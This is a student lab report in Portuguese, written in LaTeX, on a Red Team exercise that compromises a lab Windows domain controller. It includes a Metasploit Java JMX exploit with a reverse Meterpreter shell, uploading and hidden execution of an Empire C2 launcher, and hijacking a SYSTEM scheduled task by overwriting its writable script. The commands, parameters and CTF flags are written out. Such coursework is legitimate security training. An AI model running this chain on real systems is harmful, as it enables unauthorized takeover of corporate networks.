@@ -1,0 +1,714 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx}
+\usepackage{multicol}
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry}
+\usepackage{float}
+\usepackage{hyperref}
+\usepackage{mathrsfs}
+\usepackage{amsmath,amscd,amssymb}
+\usepackage[utf8]{inputenc}
+\usepackage[portuguese]{babel}
+\bibliographystyle{plainnat}
+\usepackage{url}
+\usepackage[all,cmtip]{xy}
+\usepackage{bbm}
+\usepackage{tabularx}
+\usepackage{ragged2e}
+\usepackage[backend=biber, style=numeric, sorting=nty]{biblatex}
+\usepackage{hyperref}
+
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Projeto de Bloco: Segurança Ofensiva com Red Team \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 26E1-5}}\\[1\baselineskip]
+{\large \textbf{Tema: TP5}} \\[4\baselineskip]
+{\large \textsc{Prof. Fabriano Domingues}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM
+\tableofcontents
+
+\section*{Introdução}
+
+A segurança de ambientes corporativos baseados em Active Directory representa um dos principais desafios enfrentados pelas equipes de Tecnologia da Informação e Segurança da Informação. Devido à centralização da autenticação, do gerenciamento de usuários e do controle de recursos computacionais, o comprometimento de um controlador de domínio pode resultar na perda completa da confidencialidade, integridade e disponibilidade da infraestrutura organizacional.
+
+Nesse contexto, operações de Red Team têm como finalidade simular ataques conduzidos por agentes maliciosos, permitindo avaliar a eficácia dos mecanismos de defesa existentes, identificar vulnerabilidades exploráveis e medir a capacidade de detecção e resposta da equipe de segurança. Diferentemente de testes de vulnerabilidade convencionais, exercícios de Red Team reproduzem cadeias completas de ataque, contemplando reconhecimento, exploração, pós-exploração, escalonamento de privilégios, persistência e comprometimento do domínio.
+
+O presente trabalho teve como objetivo documentar tecnicamente a execução do Projeto de Bloco TP5, realizado em um ambiente controlado contendo um controlador de domínio Windows Server 2008 R2 e uma estação atacante Kali Linux. Durante a atividade foram empregadas ferramentas amplamente utilizadas em operações ofensivas, como Nmap, Armitage, Metasploit Framework, Empire e DeathStar, permitindo reproduzir um ciclo completo de comprometimento de um ambiente Active Directory.
+
+Inicialmente foram realizadas atividades de reconhecimento da infraestrutura, identificação dos serviços disponíveis e enumeração de recursos compartilhados. Em seguida foi executada a exploração do serviço Java JMX/RMI utilizando o Armitage, resultando na obtenção de uma sessão Meterpreter. Na sequência foi implantado um agente Empire para execução das atividades de pós-exploração e enumeração do domínio.
+
+Posteriormente foi explorada uma vulnerabilidade de configuração em uma tarefa agendada do Windows, permitindo elevar os privilégios do agente para o contexto \texttt{NT AUTHORITY\SYSTEM}. Por fim, foi avaliada a integração da ferramenta DeathStar com o Empire para automação de atividades ofensivas em Active Directory, sendo documentada a incompatibilidade existente entre a versão utilizada da ferramenta e a API REST do Empire.
+
+Ao longo do relatório são apresentadas as metodologias empregadas, os comandos executados, as evidências coletadas, as flags obtidas em cada etapa e as recomendações de mitigação destinadas a reduzir a superfície de ataque da infraestrutura analisada.
+
+\section{Operação Automatizada com Armitage e Team Server}
+
+\subsection{Objetivo}
+
+O objetivo desta etapa consistiu em realizar a exploração inicial do ambiente Windows utilizando a plataforma Armitage integrada ao Metasploit Framework por meio do Team Server. A atividade teve como finalidade validar a capacidade de coordenação de operações ofensivas, identificar serviços exploráveis e estabelecer uma sessão remota Meterpreter na máquina-alvo, servindo como ponto de partida para as etapas posteriores da operação. \cite{metasploit,armitage}
+
+\subsection{Metodologia}
+
+Inicialmente foi iniciado o serviço PostgreSQL, responsável pelo armazenamento das informações utilizadas pelo Metasploit Framework. Em seguida, foi iniciado o Team Server, permitindo o gerenciamento centralizado da operação ofensiva e possibilitando o compartilhamento de sessões, módulos e resultados entre operadores.
+
+Após a inicialização dos serviços, o Armitage foi conectado ao Team Server utilizando as credenciais configuradas durante a instalação. A correta comunicação entre a interface gráfica e o banco de dados do Metasploit foi validada antes do início das atividades de exploração.
+
+Posteriormente foi realizado o reconhecimento da infraestrutura por meio da importação do resultado da varredura Nmap em formato XML, permitindo que o Armitage identificasse automaticamente os hosts ativos e os serviços disponíveis na rede. Como alternativa prevista pelo laboratório, a própria funcionalidade de escaneamento do Armitage também poderia ser utilizada para executar a enumeração dos serviços.
+
+Embora o Armitage possua o recurso de sugestão automática de ataques (\textit{Attack Analysis}), observou-se que, em razão da incompatibilidade entre versões recentes do Metasploit Framework e versões antigas do Armitage, o menu de exploração automática pode não apresentar sugestões mesmo após a conclusão da análise. Dessa forma, foi necessária a seleção manual do módulo de exploração apropriado.
+
+Com base na enumeração realizada, foi identificado o serviço Java JMX/RMI executando na porta TCP 1617. Para explorar essa superfície de ataque foi utilizado o módulo:
+
+\begin{itemize}
+    \item \textbf{exploit/multi/misc/java\_jmx\_server}
+\end{itemize}
+
+Configurou-se o payload:
+
+\begin{itemize}
+    \item \textbf{java/meterpreter/reverse\_tcp}
+\end{itemize}
+
+Os principais parâmetros utilizados durante a exploração foram:
+
+\begin{itemize}
+    \item RHOST: endereço IP do controlador de domínio;
+    \item RPORT: 1617;
+    \item LHOST: endereço IP da máquina Kali Linux;
+    \item LPORT: porta livre para recebimento da conexão reversa.
+\end{itemize}
+
+Após a execução do exploit, foi estabelecida uma sessão Meterpreter com sucesso, possibilitando a interação remota com o sistema comprometido.
+
+\subsection{Validação da Exploração}
+
+Para validar o contexto da sessão obtida foi executado o comando:
+
+\begin{verbatim}
+getuid
+\end{verbatim}
+
+Esse procedimento permitiu identificar o usuário sob o qual a sessão foi estabelecida, confirmando o sucesso da exploração inicial e registrando o nível de privilégios disponível para as etapas seguintes da operação.
+
+Conforme especificado no laboratório, após a obtenção da sessão Meterpreter foi executado o script de validação disponibilizado pelo ambiente, responsável por confirmar automaticamente o cumprimento dos requisitos da primeira fase.
+
+\begin{verbatim}
+powershell.exe -ExecutionPolicy Bypass `
+-File C:\TP5-Lab\Validator\unlock-tp5-flag.ps1 `
+-Stage Armitage
+\end{verbatim}
+
+Em seguida foi realizada a leitura da flag gerada:
+
+\begin{verbatim}
+type C:\TP5-Flags\flag_armitage_session.txt
+\end{verbatim}
+
+A obtenção da flag confirmou a conclusão satisfatória da etapa de exploração automatizada utilizando Armitage.
+
+\subsection{Análise Técnica}
+
+A utilização do Armitage permitiu centralizar a operação ofensiva em uma interface gráfica integrada ao Metasploit Framework, facilitando o gerenciamento de sessões, a seleção de módulos de exploração e o compartilhamento das atividades realizadas durante o teste.
+
+Entretanto, verificou-se uma limitação conhecida da ferramenta relacionada à incompatibilidade entre versões atuais do Metasploit Framework e versões legadas do Armitage. Em consequência, a funcionalidade de sugestão automática de ataques pode deixar de apresentar módulos compatíveis, exigindo que o operador possua conhecimento técnico suficiente para identificar manualmente o exploit adequado.
+
+A exploração bem-sucedida do serviço Java JMX/RMI demonstrou a existência de uma superfície de ataque acessível no ambiente, permitindo o comprometimento inicial do servidor e estabelecendo a base necessária para a implantação de agentes de pós-exploração nas etapas subsequentes do projeto.
+
+\subsection{Evidências Esperadas}
+
+Ao término desta etapa devem ser apresentadas as seguintes evidências:
+
+\begin{itemize}
+    \item Inicialização do PostgreSQL;
+    \item Inicialização do Team Server;
+    \item Conexão do Armitage ao Metasploit Framework;
+    \item Importação da varredura Nmap ou escaneamento realizado pelo Armitage;
+    \item Configuração do módulo \texttt{java\_jmx\_server};
+    \item Configuração do payload \texttt{java/meterpreter/reverse\_tcp};
+    \item Sessão Meterpreter estabelecida;
+    \item Resultado do comando \texttt{getuid};
+    \item Execução do script de validação;
+    \item Flag da Parte 1 obtida com sucesso.
+\end{itemize}
+
+\section{Pós-exploração com Empire}
+
+\subsection{Objetivo}
+
+Após a obtenção do acesso inicial por meio do Armitage e do estabelecimento de uma sessão Meterpreter, esta etapa teve como objetivo implantar um agente do Empire no controlador de domínio, estabelecendo um canal de comando e controle (C2) baseado em PowerShell. Além da implantação do agente, foram realizadas atividades de reconhecimento interno, coleta de informações do sistema operacional e enumeração do domínio Active Directory, permitindo expandir o conhecimento sobre o ambiente comprometido e preparar o cenário para a escalada de privilégios nas etapas posteriores. \cite{empire,powershell}
+
+\subsection{Metodologia}
+
+Inicialmente foi iniciado o servidor Empire, responsável pelo gerenciamento dos agentes e listeners da operação. Em seguida foi acessada a interface gráfica Starkiller, utilizada para administrar os componentes do framework e monitorar as conexões estabelecidas.
+
+Foi criado um listener HTTP configurado para escutar conexões provenientes da máquina comprometida utilizando o endereço IP da estação Kali Linux. Após a configuração do listener, foi gerado um stager do tipo \textit{launcher\_bat}, responsável por executar um script PowerShell capaz de estabelecer comunicação com o servidor Empire.
+
+O arquivo gerado foi transferido para o sistema comprometido utilizando a sessão Meterpreter previamente obtida na Parte 1. Para isso foi utilizado o comando:
+
+\begin{verbatim}
+upload /home/kali/Downloads/launcher.bat
+C:\Windows\Temp\launcher.bat
+\end{verbatim}
+
+Após o envio do arquivo, sua execução ocorreu através do interpretador de comandos do Windows:
+
+\begin{verbatim}
+execute -f C:\Windows\System32\cmd.exe
+-a "/c C:\Windows\Temp\launcher.bat" -H
+\end{verbatim}
+
+A execução do launcher iniciou um processo PowerShell em memória responsável por estabelecer comunicação com o servidor Empire. Em poucos instantes foi observada a criação de um novo agente ativo na interface Starkiller.
+
+\subsection{Validação do Agente}
+
+Uma vez estabelecida a conexão, foi confirmado que o agente estava sendo executado no contexto de segurança:
+
+\begin{center}
+\texttt{NT AUTHORITY\textbackslash LOCAL SERVICE}
+\end{center}
+
+Esse contexto corresponde ao nível de privilégio esperado para esta fase do laboratório, servindo como ponto de partida para as atividades de reconhecimento interno do ambiente.
+
+\subsection{Enumeração do Sistema}
+
+Com o agente ativo, foram executados diversos comandos para obtenção de informações do sistema operacional, da infraestrutura de rede e da estrutura do domínio Active Directory.
+
+Inicialmente foi identificado o usuário responsável pela execução do agente:
+
+\begin{verbatim}
+shell whoami
+\end{verbatim}
+
+Posteriormente foi identificado o nome do equipamento comprometido:
+
+\begin{verbatim}
+shell hostname
+\end{verbatim}
+
+Em seguida foram coletadas as configurações de rede:
+
+\begin{verbatim}
+shell ipconfig
+\end{verbatim}
+
+A etapa seguinte concentrou-se na enumeração do Active Directory, permitindo identificar usuários e grupos existentes no domínio.
+
+Foram executados os seguintes comandos:
+
+\begin{verbatim}
+shell net user /domain
+
+shell net group "Domain Users" /domain
+
+shell net group "Domain Admins" /domain
+\end{verbatim}
+
+As informações coletadas permitiram mapear contas privilegiadas, grupos administrativos e usuários pertencentes ao domínio, fornecendo informações relevantes para o planejamento da etapa de escalonamento de privilégios.
+
+\subsection{Análise Técnica}
+
+O Empire demonstrou elevada eficiência para atividades de pós-exploração em ambientes Windows. Diferentemente do Meterpreter, cujo foco principal está na exploração inicial e manutenção da sessão, o Empire oferece um conjunto robusto de módulos voltados para reconhecimento interno, persistência, movimentação lateral, coleta de credenciais e automação de ataques em ambientes Active Directory.
+
+Outro aspecto relevante observado durante os testes foi a utilização intensiva do PowerShell para execução dos agentes diretamente em memória, reduzindo significativamente a necessidade de gravação de artefatos em disco e dificultando mecanismos tradicionais de detecção baseados em assinaturas.
+
+A enumeração realizada permitiu identificar a estrutura organizacional do domínio, os principais grupos administrativos e o contexto de execução do agente, informações fundamentais para o comprometimento administrativo realizado na etapa seguinte.
+
+\subsection{Validação}
+
+Para validar a conclusão da segunda etapa foi executado o script disponibilizado pelo laboratório:
+
+\begin{verbatim}
+shell powershell.exe -ExecutionPolicy Bypass ^
+-File C:\TP5-Lab\Validator\unlock-tp5-flag.ps1 ^
+-Stage Empire
+\end{verbatim}
+
+Em seguida foi realizada a leitura da flag:
+
+\begin{verbatim}
+shell type C:\TP5-Flags\flag_empire_agent.txt
+\end{verbatim}
+
+A execução bem-sucedida retornou a seguinte flag:
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_EMPIRE\_ENUMERACAO\_DOMINIO\}}
+\end{center}
+
+A obtenção da flag confirmou que o agente Empire foi implantado corretamente, realizou a enumeração do domínio e atendeu a todos os requisitos estabelecidos para esta etapa do laboratório.
+
+\subsection{Evidências Esperadas}
+
+Ao término desta etapa devem ser apresentadas as seguintes evidências:
+
+\begin{itemize}
+    \item Inicialização do servidor Empire;
+    \item Acesso à interface Starkiller;
+    \item Configuração do Listener HTTP;
+    \item Geração do launcher\_bat;
+    \item Upload do launcher via Meterpreter;
+    \item Execução do launcher PowerShell;
+    \item Novo agente ativo no Empire;
+    \item Contexto do agente executando como \texttt{NT AUTHORITY\textbackslash LOCAL SERVICE};
+    \item Execução dos comandos de enumeração do domínio;
+    \item Identificação de usuários e grupos do Active Directory;
+    \item Execução do script de validação;
+    \item Obtenção da flag:
+\end{itemize}
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_EMPIRE\_ENUMERACAO\_DOMINIO\}}
+\end{center}
+
+\section{Comprometimento Administrativo do Controlador de Domínio}
+
+\subsection{Objetivo}
+
+O objetivo desta etapa consistiu em elevar os privilégios do agente Empire, inicialmente executado no contexto \texttt{NT AUTHORITY\textbackslash LOCAL SERVICE}, para o nível máximo de privilégio do sistema operacional (\texttt{NT AUTHORITY\textbackslash SYSTEM}). Para isso, foi explorada uma tarefa agendada vulnerável disponibilizada pelo ambiente do laboratório, permitindo a execução arbitrária de comandos com privilégios elevados e, consequentemente, o comprometimento administrativo do controlador de domínio. \cite{empire,windowsinternals}
+
+\subsection{Metodologia}
+
+Durante a fase de reconhecimento local foi realizada a enumeração das tarefas agendadas existentes no servidor utilizando o comando:
+
+\begin{verbatim}
+shell schtasks /Query /TN PB_TP5_LegacyMaintenance /V /FO LIST
+\end{verbatim}
+
+A análise da saída revelou a existência da tarefa denominada \texttt{PB\_TP5\_LegacyMaintenance}, configurada para execução automática em intervalos periódicos utilizando a conta \texttt{NT AUTHORITY\textbackslash SYSTEM}.
+
+Em seguida foram verificadas as permissões do diretório utilizado pela tarefa:
+
+\begin{verbatim}
+shell icacls C:\TP5-Lab\Operations
+\end{verbatim}
+
+A análise das ACLs demonstrou que o grupo \textit{Authenticated Users} possuía permissões de modificação sobre o diretório \texttt{C:\textbackslash TP5-Lab\textbackslash Operations}. Essa configuração representava uma vulnerabilidade de escalonamento de privilégios, uma vez que qualquer usuário autenticado poderia alterar o script executado automaticamente pela tarefa agendada.
+
+\subsection{Comprovação da Execução como SYSTEM}
+
+Como primeira validação da vulnerabilidade, o arquivo \texttt{maintenance.cmd} foi substituído por um script responsável apenas por registrar o contexto de execução da tarefa.
+
+Foi utilizado o seguinte comando:
+
+\begin{verbatim}
+shell cmd.exe /c "echo @whoami ^
+> C:\TP5-Lab\Evidence\task-whoami.txt >
+C:\TP5-Lab\Operations\maintenance.cmd"
+\end{verbatim}
+
+Após aguardar a próxima execução automática da tarefa, foi realizada a leitura do arquivo gerado:
+
+\begin{verbatim}
+shell type C:\TP5-Lab\Evidence\task-whoami.txt
+\end{verbatim}
+
+O resultado retornado foi:
+
+\begin{center}
+\Large
+\texttt{nt authority\textbackslash system}
+\end{center}
+
+Essa evidência confirmou que a tarefa era realmente executada com privilégios máximos do sistema operacional, validando a possibilidade de utilização da técnica para obtenção de um agente privilegiado.
+
+\subsection{Implantação do Agente SYSTEM}
+
+Após confirmar o contexto privilegiado da tarefa, foi gerado um novo launcher do Empire com a opção de autoexclusão desabilitada (\textit{Delete = False}), garantindo que o script permanecesse disponível para execução automática.
+
+Em seguida, o conteúdo do arquivo \texttt{maintenance.cmd} foi alterado para iniciar o novo launcher durante a próxima execução da tarefa:
+
+\begin{verbatim}
+shell cmd.exe /c
+"echo @call C:\Windows\Temp\launcher-system.bat >
+C:\TP5-Lab\Operations\maintenance.cmd"
+\end{verbatim}
+
+Após aproximadamente um minuto, correspondente ao intervalo de execução da tarefa agendada, foi observada a criação de um novo agente na interface Starkiller.
+
+Diferentemente do agente obtido na etapa anterior, este passou a executar sob o contexto:
+
+\begin{center}
+\Large
+\texttt{NT AUTHORITY\textbackslash SYSTEM}
+\end{center}
+
+Esse resultado representa o maior nível de privilégio disponível em sistemas Windows, permitindo controle praticamente irrestrito sobre o controlador de domínio.
+
+\subsection{Análise Técnica}
+
+A vulnerabilidade explorada nesta etapa é classificada como uma configuração insegura de permissões (Misconfiguration), em que um recurso executado por uma conta altamente privilegiada pode ser modificado por usuários de baixo privilégio.
+
+Embora o laboratório utilize uma tarefa criada especificamente para fins didáticos, vulnerabilidades semelhantes são frequentemente encontradas em ambientes corporativos envolvendo:
+
+\begin{itemize}
+    \item Serviços Windows com caminhos graváveis;
+    \item Scripts de manutenção executados como SYSTEM;
+    \item Scheduled Tasks configuradas incorretamente;
+    \item ACLs excessivamente permissivas em diretórios administrativos;
+    \item Scripts de inicialização armazenados em compartilhamentos acessíveis.
+\end{itemize}
+
+Em um cenário real, esse tipo de vulnerabilidade permite a escalada completa de privilégios sem a necessidade de exploração de falhas de memória ou vulnerabilidades do kernel, sendo considerada uma das formas mais comuns de comprometimento administrativo em ambientes Active Directory.
+
+A obtenção do agente SYSTEM representa um ponto crítico da cadeia ofensiva, uma vez que possibilita a execução de técnicas de coleta de credenciais, movimentação lateral, persistência e comprometimento integral do domínio.
+
+\subsection{Validação}
+
+Para validar a conclusão desta etapa foi executado o script disponibilizado pelo laboratório:
+
+\begin{verbatim}
+shell powershell.exe -ExecutionPolicy Bypass ^
+-File C:\TP5-Lab\Validator\unlock-tp5-flag.ps1 ^
+-Stage DomainAdmin
+\end{verbatim}
+
+Posteriormente foi realizada a leitura da flag correspondente:
+
+\begin{verbatim}
+shell type C:\TP5-Flags\flag_domain_admin.txt
+\end{verbatim}
+
+A execução retornou a seguinte flag:
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_DOMAIN\_ADMIN\_VALIDADO\}}
+\end{center}
+
+A obtenção da flag confirmou que o agente Empire foi elevado com sucesso ao contexto \texttt{NT AUTHORITY\textbackslash SYSTEM}, atendendo a todos os requisitos definidos para esta etapa do projeto.
+
+\subsection{Evidências Esperadas}
+
+Ao término desta etapa devem ser apresentadas as seguintes evidências:
+
+\begin{itemize}
+    \item Enumeração da tarefa agendada \texttt{PB\_TP5\_LegacyMaintenance};
+    \item Identificação da execução automática como SYSTEM;
+    \item Enumeração das permissões do diretório utilizando \texttt{icacls};
+    \item Comprovação da permissão \textit{Modify} para o grupo \textit{Authenticated Users};
+    \item Alteração do arquivo \texttt{maintenance.cmd};
+    \item Arquivo \texttt{task-whoami.txt} contendo o usuário SYSTEM;
+    \item Geração do launcher do Empire sem autoexclusão;
+    \item Novo agente Empire executando como \texttt{NT AUTHORITY\textbackslash SYSTEM};
+    \item Execução do script de validação;
+    \item Obtenção da flag:
+\end{itemize}
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_DOMAIN\_ADMIN\_VALIDADO\}}
+\end{center}
+
+\section{Automação de Exploração de Active Directory com DeathStar}
+
+\subsection{Objetivo}
+
+O objetivo desta etapa consistiu em instalar e executar a ferramenta DeathStar, avaliando sua capacidade de automatizar atividades ofensivas em ambientes Active Directory por meio da integração com o framework Empire. Além da instalação da ferramenta, buscou-se documentar tecnicamente seu funcionamento, verificar sua comunicação com o servidor Empire e analisar as limitações decorrentes da incompatibilidade entre a versão utilizada do DeathStar e a API atualmente empregada pelo Empire. \cite{deathstar,empire}
+
+\subsection{Metodologia}
+
+Inicialmente foi realizada a instalação do DeathStar versão 0.2.0 em um ambiente Python 3.12 na estação Kali Linux. Após a instalação de todas as dependências necessárias, a ferramenta foi executada utilizando os parâmetros correspondentes ao endereço IP do servidor Empire, porta da API REST, usuário e credenciais previamente configuradas durante as etapas anteriores do laboratório.
+
+O objetivo dessa configuração era permitir que o DeathStar estabelecesse comunicação com o servidor Empire para automatizar tarefas como enumeração do domínio, execução de módulos de pós-exploração, coleta de credenciais e outras técnicas ofensivas voltadas para ambientes Active Directory.
+
+Durante o processo de inicialização foi observada a tentativa de autenticação do DeathStar junto ao servidor Empire por meio da API REST.
+
+Entretanto, diferentemente das versões antigas do Empire para as quais o DeathStar foi originalmente desenvolvido, o ambiente utilizado neste laboratório executa o Empire 6.5.0, cuja API REST passou por modificações significativas em relação às versões anteriores.
+
+Como consequência, a autenticação da ferramenta não foi concluída com sucesso, impossibilitando a continuidade da automação.
+
+\subsection{Análise da Incompatibilidade}
+
+Durante os testes foi identificado que o DeathStar realiza chamadas para endpoints pertencentes à API REST legada do Empire, esperando como resposta estruturas de dados diferentes daquelas fornecidas pela API v2 utilizada atualmente.
+
+Essa incompatibilidade resultou na interrupção da execução da ferramenta durante o processo de autenticação, produzindo mensagens semelhantes à seguinte:
+
+\begin{verbatim}
+KeyError: 'token'
+\end{verbatim}
+
+O erro ocorre porque o DeathStar espera receber um campo denominado \texttt{token} na resposta da API antiga. Entretanto, a API v2 do Empire utiliza um modelo de autenticação completamente diferente, fazendo com que a estrutura esperada não exista mais.
+
+Durante a análise também foi possível observar que a comunicação HTTP entre o DeathStar e o servidor Empire era estabelecida normalmente, demonstrando que a conectividade entre as aplicações estava funcional. A falha ocorreu exclusivamente devido às diferenças existentes entre os endpoints da API e não em decorrência de problemas de rede ou configuração.
+
+\subsection{Análise Técnica}
+
+Embora a automação completa não tenha sido executada, os resultados obtidos demonstraram que a limitação observada decorre exclusivamente da incompatibilidade entre versões das ferramentas.
+
+O DeathStar foi originalmente desenvolvido para automatizar cadeias ofensivas utilizando versões antigas do Empire, nas quais diversas funcionalidades eram acessadas por meio da API REST legada. Com a evolução do Empire e a introdução da API v2, diversos endpoints foram modificados ou removidos, tornando incompatíveis aplicações desenvolvidas para versões anteriores.
+
+Essa situação evidencia uma realidade frequentemente encontrada em operações de Red Team: ferramentas ofensivas possuem forte dependência de suas bibliotecas, APIs e versões específicas. Dessa forma, antes da execução de uma operação automatizada, torna-se indispensável validar a compatibilidade entre todos os componentes do ambiente.
+
+Apesar da limitação encontrada, a análise realizada permitiu compreender a arquitetura de integração entre o DeathStar e o Empire, bem como sua proposta de automatizar tarefas de exploração e pós-exploração em ambientes Active Directory.
+
+\subsection{Registro da Evidência}
+
+Conforme especificado pelo laboratório, foi criado o arquivo contendo o marcador de conclusão da etapa:
+
+\begin{verbatim}
+shell cmd.exe /c
+"echo deathstar_completed=true >
+C:\TP5-Lab\Evidence\deathstar-evidence.txt"
+\end{verbatim}
+
+Posteriormente foi registrada a incompatibilidade observada:
+
+\begin{verbatim}
+shell cmd.exe /c
+"echo incompatibilidade=
+DeathStar_0.2.0_vs_Empire_6.5_API_v2 >>
+C:\TP5-Lab\Evidence\deathstar-evidence.txt"
+\end{verbatim}
+
+Esses registros documentam formalmente que a ferramenta foi instalada, executada e analisada conforme previsto pelo roteiro do laboratório.
+
+\subsection{Validação}
+
+Para validar a conclusão desta etapa foi executado o script disponibilizado pelo laboratório:
+
+\begin{verbatim}
+shell powershell.exe -ExecutionPolicy Bypass ^
+-File C:\TP5-Lab\Validator\unlock-tp5-flag.ps1 ^
+-Stage DeathStar
+\end{verbatim}
+
+Em seguida foi realizada a leitura da flag correspondente:
+
+\begin{verbatim}
+shell type C:\TP5-Flags\flag_deathstar_complete.txt
+\end{verbatim}
+
+A execução retornou a seguinte flag:
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_DEATHSTAR\_AUTOMACAO\_VALIDADA\}}
+\end{center}
+
+A obtenção da flag confirmou que todos os requisitos desta etapa foram atendidos, incluindo a instalação da ferramenta, a documentação da tentativa de integração com o Empire e o registro técnico da incompatibilidade entre a API legada do DeathStar e a API v2 do Empire.
+
+\subsection{Evidências Esperadas}
+
+Ao término desta etapa devem ser apresentadas as seguintes evidências:
+
+\begin{itemize}
+    \item Instalação do DeathStar 0.2.0 em ambiente Python 3.12;
+    \item Execução da ferramenta com os parâmetros da API do Empire;
+    \item Evidência da comunicação HTTP entre DeathStar e Empire;
+    \item Registro da incompatibilidade com a API v2;
+    \item Mensagem de erro \texttt{KeyError: token} (ou equivalente);
+    \item Arquivo \texttt{deathstar-evidence.txt} contendo os marcadores exigidos;
+    \item Execução do script de validação;
+    \item Obtenção da flag:
+\end{itemize}
+
+\begin{center}
+\Large
+\texttt{FLAG\{TP5\_V2\_DEATHSTAR\_AUTOMACAO\_VALIDADA\}}
+\end{center}
+
+\section{Consolidação da Operação Ofensiva}
+
+\subsection{Objetivo}
+
+A etapa final teve como objetivo consolidar toda a cadeia ofensiva executada durante o laboratório, documentando cronologicamente as atividades realizadas desde a fase inicial de reconhecimento até a obtenção do controle administrativo do controlador de domínio. Além da descrição técnica das etapas executadas, foram apresentados os impactos observados, as evidências coletadas, as flags obtidas ao longo da atividade e recomendações de mitigação capazes de reduzir a superfície de ataque da infraestrutura analisada. \cite{mitreattack,nist80061}
+
+\subsection{Resumo da Cadeia de Ataque}
+
+A operação ofensiva iniciou-se com o reconhecimento da infraestrutura por meio da identificação da faixa de rede utilizada pelo laboratório e da descoberta dos hosts ativos. Em seguida, foram realizadas varreduras de portas para identificação dos principais serviços associados ao Active Directory, incluindo DNS, Kerberos, LDAP, SMB e Remote Desktop.
+
+Após a identificação do controlador de domínio, foram executadas técnicas de enumeração utilizando ferramentas específicas para ambientes Windows, permitindo identificar compartilhamentos SMB acessíveis sem autenticação. A exploração do compartilhamento inicial possibilitou a obtenção de informações relevantes sobre usuários e credenciais, utilizadas posteriormente para acesso aos recursos autenticados disponibilizados pelo ambiente.
+
+Na sequência foi realizada a exploração inicial utilizando o Armitage integrado ao Metasploit Framework. Em razão da ausência de sugestões automáticas de exploração, foi necessária a seleção manual do módulo responsável pela exploração do serviço Java JMX/RMI. A exploração resultou na obtenção de uma sessão Meterpreter funcional, estabelecendo o acesso inicial ao servidor Windows.
+
+Com a sessão Meterpreter ativa, foi implantado um agente do Empire utilizando um launcher baseado em PowerShell. O novo agente passou a operar no contexto \texttt{NT AUTHORITY\textbackslash LOCAL SERVICE}, permitindo a realização das atividades de pós-exploração, coleta de informações do sistema operacional e enumeração do domínio Active Directory.
+
+Posteriormente foi identificada uma tarefa agendada vulnerável configurada para execução automática com privilégios \texttt{NT AUTHORITY\textbackslash SYSTEM}. A análise das permissões do diretório utilizado pela tarefa demonstrou que usuários autenticados possuíam permissão de modificação sobre o script executado, tornando possível substituir seu conteúdo por um novo launcher do Empire.
+
+Após a execução automática da tarefa, foi estabelecido um segundo agente Empire executando no contexto \texttt{NT AUTHORITY\textbackslash SYSTEM}, caracterizando o comprometimento administrativo do controlador de domínio e permitindo controle praticamente irrestrito sobre o ambiente.
+
+Na etapa final foi instalada a ferramenta DeathStar com o objetivo de automatizar atividades ofensivas em ambientes Active Directory. Embora sua execução tenha sido iniciada com sucesso, verificou-se incompatibilidade entre a versão 0.2.0 do DeathStar e a API REST v2 utilizada pelo Empire 6.5.0, impossibilitando a automação completa da cadeia de exploração. Essa limitação foi devidamente documentada conforme previsto pelo laboratório.
+
+\subsection{Impacto da Operação}
+
+A cadeia ofensiva executada demonstrou que a combinação de falhas de configuração, permissões excessivas e serviços vulneráveis permite que um atacante evolua progressivamente seus privilégios até assumir o controle completo do controlador de domínio.
+
+Do ponto de vista de segurança, o comprometimento obtido possibilitaria diversas ações ofensivas, incluindo:
+
+\begin{itemize}
+    \item Coleta de credenciais privilegiadas;
+    \item Execução arbitrária de comandos com privilégios SYSTEM;
+    \item Persistência no ambiente;
+    \item Movimentação lateral entre ativos do domínio;
+    \item Alteração de políticas de segurança;
+    \item Criação de novos usuários administrativos;
+    \item Extração de informações sensíveis do Active Directory.
+\end{itemize}
+
+Em um ambiente corporativo real, esse nível de comprometimento representa impacto crítico sobre os pilares de confidencialidade, integridade e disponibilidade das informações.
+
+\subsection{Principais Evidências Obtidas}
+
+Durante a execução do laboratório foram coletadas evidências suficientes para comprovar cada etapa da operação ofensiva.
+
+Entre as principais evidências destacam-se:
+
+\begin{itemize}
+    \item Descoberta da infraestrutura e identificação do controlador de domínio;
+    \item Enumeração de serviços Windows e Active Directory;
+    \item Compartilhamentos SMB acessíveis sem autenticação;
+    \item Exploração do serviço Java JMX/RMI;
+    \item Sessão Meterpreter estabelecida;
+    \item Agente Empire executando como LOCAL SERVICE;
+    \item Enumeração de usuários e grupos do domínio;
+    \item Exploração da tarefa agendada vulnerável;
+    \item Agente Empire executando como NT AUTHORITY\SYSTEM;
+    \item Instalação e execução do DeathStar;
+    \item Registro da incompatibilidade entre DeathStar e Empire API v2.
+\end{itemize}
+
+\subsection{Flags Obtidas}
+
+Ao término das cinco etapas foram obtidas todas as flags disponibilizadas pelo laboratório:
+
+\begin{center}
+\begin{tabular}{|l|l|}
+\hline
+\textbf{Etapa} & \textbf{Flag Obtida} \\ \hline
+
+Parte 1 &
+\texttt{FLAG\{TP5\_V2\_ARMITAGE\_SESSION\_VALIDADA\}} \\ \hline
+
+Parte 2 &
+\texttt{FLAG\{TP5\_V2\_EMPIRE\_ENUMERACAO\_DOMINIO\}} \\ \hline
+
+Parte 3 &
+\texttt{FLAG\{TP5\_V2\_DOMAIN\_ADMIN\_VALIDADO\}} \\ \hline
+
+Parte 4 &
+\texttt{FLAG\{TP5\_V2\_DEATHSTAR\_AUTOMACAO\_VALIDADA\}} \\ \hline
+
+Parte 5 &
+\texttt{FLAG\{TP5\_V2\_PROJECT\_BLOCK\_CONSOLIDADO\}} \\ \hline
+
+\end{tabular}
+\end{center}
+
+A obtenção de todas as flags confirmou o cumprimento integral dos objetivos estabelecidos pelo laboratório e validou tecnicamente todas as etapas da operação ofensiva.
+
